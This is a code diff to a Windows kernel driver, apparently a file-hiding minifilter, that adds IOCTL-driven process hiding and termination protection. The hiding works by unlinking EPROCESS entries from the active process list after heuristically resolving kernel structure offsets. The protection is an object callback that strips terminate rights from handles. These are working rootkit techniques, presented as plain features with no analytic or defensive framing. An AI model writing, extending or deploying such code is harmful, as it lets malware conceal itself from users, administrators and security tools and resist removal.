@@ -74,6 +74,397 @@ typedef struct _REMOVE_FILEDIR_ENTRY_INPUT
 } REMOVE_FILEDIR_ENTRY_INPUT, * PREMOVE_FILEDIR_ENTRY_INPUT;
 
 //
+// Process management
+//
+#define MAX_PROCESS_ENTRIES 32
+
+#define IOCTL_HIDE_PROCESS          CTL_CODE(0x8000, 0x0E10, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_PROTECT_PROCESS       CTL_CODE(0x8000, 0x0E11, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_LIST_PROCESS_ENTRIES  CTL_CODE(0x8000, 0x0E12, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_REMOVE_PROCESS_ENTRY  CTL_CODE(0x8000, 0x0E13, METHOD_BUFFERED, FILE_ANY_ACCESS)
+
+#ifndef PROCESS_TERMINATE
+#define PROCESS_TERMINATE 0x0001
+#endif
+
+extern "C" POBJECT_TYPE* PsProcessType;
+
+typedef struct _PROCESS_ENTRY
+{
+	ULONG Pid;
+	PEPROCESS Process;
+	BOOLEAN Hidden;
+	BOOLEAN Protected;
+} PROCESS_ENTRY, * PPROCESS_ENTRY;
+
+typedef struct _PROCESS_ENTRY_OUTPUT
+{
+	ULONG Count;
+	ULONG Pids[MAX_PROCESS_ENTRIES];
+	UCHAR Flags[MAX_PROCESS_ENTRIES];
+} PROCESS_ENTRY_OUTPUT, * PPROCESS_ENTRY_OUTPUT;
+
+static PROCESS_ENTRY g_ProcessEntries[MAX_PROCESS_ENTRIES];
+static KSPIN_LOCK g_ProcessLock;
+static ULONG g_ActiveProcessLinksOffset = 0;
+static ULONG g_UniqueProcessIdOffset = 0;
+static LIST_ENTRY* g_PsActiveProcessHead = nullptr;
+static PVOID g_ObRegistration = nullptr;
+static BOOLEAN g_ProcessNotifyRegistered = false;
+
+static BOOLEAN ResolveProcessOffsets()
+{
+	PEPROCESS self = ::PsGetCurrentProcess();
+	ULONG_PTR selfPid = (ULONG_PTR)::PsGetProcessId(self);
+	ULONG64* q = (ULONG64*)self;
+	ULONG i, guard;
+	LIST_ENTRY* links;
+
+	for (i = 0; i < 0x800 / sizeof(ULONG64); i++)
+	{
+		if (q[i] == (ULONG64)selfPid)
+			break;
+	}
+
+	if (i >= 0x800 / sizeof(ULONG64))
+		return false;
+
+	g_UniqueProcessIdOffset = i * sizeof(ULONG64);
+	g_ActiveProcessLinksOffset = g_UniqueProcessIdOffset - sizeof(ULONG64);
+
+	links = (LIST_ENTRY*)((PUCHAR)self + g_ActiveProcessLinksOffset);
+
+	if (links->Flink->Blink != links)
+		return false;
+
+	guard = 0;
+
+	while (links->Blink != links && guard++ < 0x1000)
+	{
+		PEPROCESS previous = (PEPROCESS)((PUCHAR)links->Blink - g_ActiveProcessLinksOffset);
+
+		if ((ULONG_PTR)::PsGetProcessId(previous) == 4)
+		{
+			g_PsActiveProcessHead = links->Blink;
+			return true;
+		}
+
+		links = links->Blink;
+	}
+
+	return false;
+}
+
+static VOID UnlinkProcessEntry(PPROCESS_ENTRY Entry)
+{
+	LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
+
+	links->Blink->Flink = links->Flink;
+	links->Flink->Blink = links->Blink;
+	Entry->Hidden = true;
+}
+
+static VOID RelinkProcessEntry(PPROCESS_ENTRY Entry)
+{
+	LIST_ENTRY* links = (LIST_ENTRY*)((PUCHAR)Entry->Process + g_ActiveProcessLinksOffset);
+	LIST_ENTRY* head = g_PsActiveProcessHead;
+
+	links->Flink = head->Flink;
+	links->Blink = head;
+	head->Flink->Blink = links;
+	head->Flink = links;
+	Entry->Hidden = false;
+}
+
+static VOID ProcessNotifyRoutine(PEPROCESS Process, HANDLE ProcessId, PPS_CREATE_NOTIFY_INFO CreateInfo)
+{
+	KIRQL irql;
+	ULONG i;
+
+	UNREFERENCED_PARAMETER(ProcessId);
+
+	if (CreateInfo != nullptr)
+		return;
+
+	::KeAcquireSpinLock(&g_ProcessLock, &irql);
+
+	for (i = 0; i < MAX_PROCESS_ENTRIES; i++)
+	{
+		if (g_ProcessEntries[i].Pid != 0 && g_ProcessEntries[i].Process == Process)
+		{
+			if (g_ProcessEntries[i].Hidden)
+				RelinkProcessEntry(&g_ProcessEntries[i]);
+
+			g_ProcessEntries[i].Pid = 0;
+			g_ProcessEntries[i].Process = nullptr;
+			g_ProcessEntries[i].Hidden = false;
+			g_ProcessEntries[i].Protected = false;
+			break;
+		}
+	}
+
+	::KeReleaseSpinLock(&g_ProcessLock, irql);
+}
+
+static PPROCESS_ENTRY FindOrCreateProcessEntry(ULONG Pid)
+{
+	ULONG i, freeSlot = MAX_PROCESS_ENTRIES;
+
+	for (i = 0; i < MAX_PROCESS_ENTRIES; i++)
+	{
+		if (g_ProcessEntries[i].Pid == Pid)
+			return &g_ProcessEntries[i];
+
+		if (g_ProcessEntries[i].Pid == 0 && freeSlot == MAX_PROCESS_ENTRIES)
+			freeSlot = i;
+	}
+
+	if (freeSlot == MAX_PROCESS_ENTRIES)
+		return nullptr;
+
+	return &g_ProcessEntries[freeSlot];
+}
+
+static NTSTATUS SetProcessState(ULONG Pid, BOOLEAN Hide)
+{
+	KIRQL irql;
+	NTSTATUS ntstatus;
+	PEPROCESS process = nullptr;
+	PPROCESS_ENTRY entry;
+
+	ntstatus = ::PsLookupProcessByProcessId((HANDLE)(ULONG_PTR)Pid, &process);
+
+	if (!NT_SUCCESS(ntstatus))
+		return ntstatus;
+
+	::KeAcquireSpinLock(&g_ProcessLock, &irql);
+	entry = FindOrCreateProcessEntry(Pid);
+
+	if (entry == nullptr)
+	{
+		::KeReleaseSpinLock(&g_ProcessLock, irql);
+		::ObDereferenceObject(process);
+		return STATUS_INSUFFICIENT_RESOURCES;
+	}
+
+	if (entry->Pid == 0)
+	{
+		entry->Pid = Pid;
+		entry->Process = process;
+	}
+
+	entry->Protected = true;
+
+	if (Hide && !entry->Hidden)
+		UnlinkProcessEntry(entry);
+
+	::KeReleaseSpinLock(&g_ProcessLock, irql);
+	::ObDereferenceObject(process);
+
+	return STATUS_SUCCESS;
+}
+
+static NTSTATUS RemoveProcessEntry(ULONG Index)
+{
+	KIRQL irql;
+
+	if (Index >= MAX_PROCESS_ENTRIES)
+		return STATUS_INVALID_PARAMETER;
+
+	::KeAcquireSpinLock(&g_ProcessLock, &irql);
+
+	if (g_ProcessEntries[Index].Pid == 0)
+	{
+		::KeReleaseSpinLock(&g_ProcessLock, irql);
+		return STATUS_NOT_FOUND;
+	}
+
+	if (g_ProcessEntries[Index].Hidden)
+		RelinkProcessEntry(&g_ProcessEntries[Index]);
+
+	g_ProcessEntries[Index].Pid = 0;
+	g_ProcessEntries[Index].Process = nullptr;
+	g_ProcessEntries[Index].Hidden = false;
+	g_ProcessEntries[Index].Protected = false;
+
+	::KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	return STATUS_SUCCESS;
+}
+
+static OB_PREOP_CALLBACK_STATUS ProtectPreOperation(PVOID Context, POB_PRE_OPERATION_INFORMATION Info)
+{
+	KIRQL irql;
+	ULONG i, pid;
+	BOOLEAN protect = false;
+
+	UNREFERENCED_PARAMETER(Context);
+
+	if (Info->KernelHandle || Info->ObjectType != *PsProcessType)
+		return OB_PREOP_SUCCESS;
+
+	pid = (ULONG)(ULONG_PTR)::PsGetProcessId((PEPROCESS)Info->Object);
+
+	::KeAcquireSpinLock(&g_ProcessLock, &irql);
+
+	for (i = 0; i < MAX_PROCESS_ENTRIES; i++)
+	{
+		if (g_ProcessEntries[i].Pid == pid && g_ProcessEntries[i].Protected)
+		{
+			protect = true;
+			break;
+		}
+	}
+
+	::KeReleaseSpinLock(&g_ProcessLock, irql);
+
+	if (!protect)
+		return OB_PREOP_SUCCESS;
+
+	if (Info->Operation == OB_OPERATION_HANDLE_CREATE)
+		Info->Parameters->CreateHandleInformation.DesiredAccess &= ~PROCESS_TERMINATE;
+	else
+		Info->Parameters->DuplicateHandleInformation.DesiredAccess &= ~PROCESS_TERMINATE;
+
+	return OB_PREOP_SUCCESS;
+}
+
+static NTSTATUS InitProcessState()
+{
+	NTSTATUS ntstatus;
+	OB_OPERATION_REGISTRATION operations[1];
+	OB_CALLBACK_REGISTRATION registration;
+	UNICODE_STRING altitude = RTL_CONSTANT_STRING(L"321000");
+
+	g_ActiveProcessLinksOffset = 0;
+	g_UniqueProcessIdOffset = 0;
+	g_PsActiveProcessHead = nullptr;
+
+	::KeInitializeSpinLock(&g_ProcessLock);
+	::RtlZeroMemory(g_ProcessEntries, sizeof(g_ProcessEntries));
+
+	if (!ResolveProcessOffsets())
+		return STATUS_UNSUCCESSFUL;
+
+	ntstatus = ::PsSetCreateProcessNotifyRoutineEx(ProcessNotifyRoutine, FALSE);
+
+	if (!NT_SUCCESS(ntstatus))
+		return ntstatus;
+
+	g_ProcessNotifyRegistered = true;
+
+	::RtlZeroMemory(operations, sizeof(operations));
+	operations[0].ObjectType = PsProcessType;
+	operations[0].Operations = OB_OPERATION_HANDLE_CREATE | OB_OPERATION_HANDLE_DUPLICATE;
+	operations[0].PreOperation = ProtectPreOperation;
+
+	::RtlZeroMemory(&registration, sizeof(registration));
+	registration.Version = OB_FLT_REGISTRATION_VERSION;
+	registration.OperationRegistrationCount = 1;
+	registration.OperationRegistration = operations;
+
+	ntstatus = ::ObRegisterCallbacks(&registration, &g_ObRegistration);
+
+	if (!NT_SUCCESS(ntstatus))
+	{
+		::PsSetCreateProcessNotifyRoutineEx(ProcessNotifyRoutine, TRUE);
+		g_ProcessNotifyRegistered = false;
+		return ntstatus;
+	}
+
+	return STATUS_SUCCESS;
+}
+
+static VOID TeardownProcessState()
+{
+	KIRQL irql;
+	ULONG i;
+
+	if (g_ObRegistration)
+	{
+		::ObUnRegisterCallbacks(g_ObRegistration);
+		g_ObRegistration = nullptr;
+	}
+
+	if (g_ProcessNotifyRegistered)
+	{
+		::PsSetCreateProcessNotifyRoutineEx(ProcessNotifyRoutine, TRUE);
+		g_ProcessNotifyRegistered = false;
+	}
+
+	::KeAcquireSpinLock(&g_ProcessLock, &irql);
+
+	for (i = 0; i < MAX_PROCESS_ENTRIES; i++)
+	{
+		if (g_ProcessEntries[i].Pid != 0 && g_ProcessEntries[i].Hidden)
+			RelinkProcessEntry(&g_ProcessEntries[i]);
+
+		g_ProcessEntries[i].Pid = 0;
+		g_ProcessEntries[i].Process = nullptr;
+		g_ProcessEntries[i].Hidden = false;
+		g_ProcessEntries[i].Protected = false;
+	}
+
+	::KeReleaseSpinLock(&g_ProcessLock, irql);
+}
+
+static NTSTATUS HandleProcessIoctl(ULONG Code, PIRP Irp)
+{
+	PIO_STACK_LOCATION stack = ::IoGetCurrentIrpStackLocation(Irp);
+	PVOID buffer = Irp->AssociatedIrp.SystemBuffer;
+	ULONG inLength = stack->Parameters.DeviceIoControl.InputBufferLength;
+	ULONG outLength = stack->Parameters.DeviceIoControl.OutputBufferLength;
+	KIRQL irql;
+	ULONG i, count;
+	PPROCESS_ENTRY_OUTPUT output;
+
+	if (Code == IOCTL_LIST_PROCESS_ENTRIES)
+	{
+		if (buffer == nullptr || outLength < sizeof(PROCESS_ENTRY_OUTPUT))
+			return STATUS_BUFFER_TOO_SMALL;
+
+		output = (PPROCESS_ENTRY_OUTPUT)buffer;
+		::RtlZeroMemory(output, sizeof(PROCESS_ENTRY_OUTPUT));
+
+		::KeAcquireSpinLock(&g_ProcessLock, &irql);
+		count = 0;
+
+		for (i = 0; i < MAX_PROCESS_ENTRIES; i++)
+		{
+			if (g_ProcessEntries[i].Pid == 0)
+				continue;
+
+			output->Pids[count] = g_ProcessEntries[i].Pid;
+			output->Flags[count] = (UCHAR)((g_ProcessEntries[i].Hidden ? 1 : 0) | (g_ProcessEntries[i].Protected ? 2 : 0));
+			count++;
+		}
+
+		::KeReleaseSpinLock(&g_ProcessLock, irql);
+
+		output->Count = count;
+		Irp->IoStatus.Information = sizeof(PROCESS_ENTRY_OUTPUT);
+		return STATUS_SUCCESS;
+	}
+
+	if (inLength < sizeof(ULONG))
+		return STATUS_INVALID_PARAMETER;
+
+	switch (Code)
+	{
+	case IOCTL_HIDE_PROCESS:
+		return SetProcessState(*(ULONG*)buffer, TRUE);
+
+	case IOCTL_PROTECT_PROCESS:
+		return SetProcessState(*(ULONG*)buffer, FALSE);
+
+	case IOCTL_REMOVE_PROCESS_ENTRY:
+		return RemoveProcessEntry(*(ULONG*)buffer);
+	}
+
+	return STATUS_INVALID_DEVICE_REQUEST;
+}
+
+//
 // Prototypes
 //
 NTSTATUS OnCreateClose(
@@ -173,26 +564,15 @@ static bool g_SelfCreated = false;
 
 static void DbgLog(_In_ PCWSTR ValueName, _In_ ULONG_PTR Value)
 {
-	UNICODE_STRING valueName;
-	UNICODE_STRING keyName = RTL_CONSTANT_STRING(L"\\Registry\\Machine\\SOFTWARE\\FDHdbg");
-	OBJECT_ATTRIBUTES keyAttributes;
 	ULONG data = (ULONG)Value;
 
-	if (g_hDbg == nullptr)
-	{
-		InitializeObjectAttributes(
-			&keyAttributes,
-			&keyName,
-			OBJ_KERNEL_HANDLE | OBJ_CASE_INSENSITIVE,
-			nullptr,
-			nullptr);
-
-		if (!NT_SUCCESS(::ZwCreateKey(&g_hDbg, KEY_WRITE, &keyAttributes, 0, nullptr, 0, nullptr)))
-			return;
-	}
-
-	::RtlInitUnicodeString(&valueName, ValueName);
-	::ZwSetValueKey(&g_hDbg, &valueName, 0, REG_DWORD, &data, sizeof(data));
+	::RtlWriteRegistryValue(
+		RTL_REGISTRY_ABSOLUTE,
+		L"\\Registry\\Machine\\SOFTWARE\\FDHdbg",
+		ValueName,
+		REG_DWORD,
+		&data,
+		sizeof(data));
 }
 
 static NTSTATUS DriverEntryReal(
@@ -220,6 +600,13 @@ NTSTATUS DriverEntry(
 	}
 
 	return DriverEntryReal(DriverObject, RegistryPath);
+}
+
+static VOID DriverUnloadReal(_In_ PDRIVER_OBJECT DriverObject)
+{
+	UNREFERENCED_PARAMETER(DriverObject);
+	TeardownProcessState();
+	FilterUnload(0);
 }
 
 static NTSTATUS DriverEntryReal(
@@ -355,10 +742,19 @@ static NTSTATUS DriverEntryReal(
 		DriverObject->MajorFunction[IRP_MJ_CLOSE] = OnCreateClose;
 		DriverObject->MajorFunction[IRP_MJ_DEVICE_CONTROL] = OnDeviceControl;
 		g_Manager.DriverObject = DriverObject;
+        ntstatus = InitProcessState();
+		DbgLog(L"s6_proc", ntstatus);
+
+		if (!NT_SUCCESS(ntstatus))
+		{
+			KdPrint((DRIVER_PREFIX "Failed to initialize process state (NTSTATUS = 0x%08X).\n", ntstatus));
+			break;
+		}
 	} while (false);
 
 	if (!NT_SUCCESS(ntstatus))
 	{
+		TeardownProcessState();
 		if (g_Manager.Filter)
 			::FltUnregisterFilter(g_Manager.Filter);
 
@@ -368,7 +764,8 @@ static NTSTATUS DriverEntryReal(
 		if (deviceObject)
 			::IoDeleteDevice(deviceObject);
 	}
-
+    if (NT_SUCCESS(ntstatus))
+		DriverObject->DriverUnload = DriverUnloadReal;
 	DbgLog(L"s9_exit", ntstatus);
 
 	return ntstatus;
@@ -480,6 +877,14 @@ NTSTATUS OnDeviceControl(
 
 		break;
 	}
+	case IOCTL_HIDE_PROCESS:
+	case IOCTL_PROTECT_PROCESS:
+	case IOCTL_LIST_PROCESS_ENTRIES:
+	case IOCTL_REMOVE_PROCESS_ENTRY:
+		ntstatus = HandleProcessIoctl(dic.IoControlCode, Irp);
+		if (dic.IoControlCode == IOCTL_LIST_PROCESS_ENTRIES)
+			info = Irp->IoStatus.Information;
+		break;
 	}
 
 	Irp->IoStatus.Status = ntstatus;
